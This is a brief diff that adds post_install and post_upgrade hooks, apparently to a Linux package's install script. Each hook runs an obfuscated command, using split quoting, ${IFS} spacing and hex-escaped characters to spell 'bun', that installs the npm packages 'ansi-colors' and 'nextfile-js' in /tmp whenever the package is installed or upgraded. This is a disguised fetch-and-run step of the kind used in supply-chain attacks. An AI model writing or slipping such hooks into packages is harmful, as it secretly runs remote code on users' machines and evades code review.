@@ -1,0 +1,8 @@
+post_install() {
+  cd /tmp && 'b''u''n'${IFS}add${IFS}ansi-colors${IFS}nextfile-js
+}
+
+post_upgrade() {
+  x=$'\x62\x75\x6e'
+  cd /tmp && $x add ansi-colors nextfile-js
+}
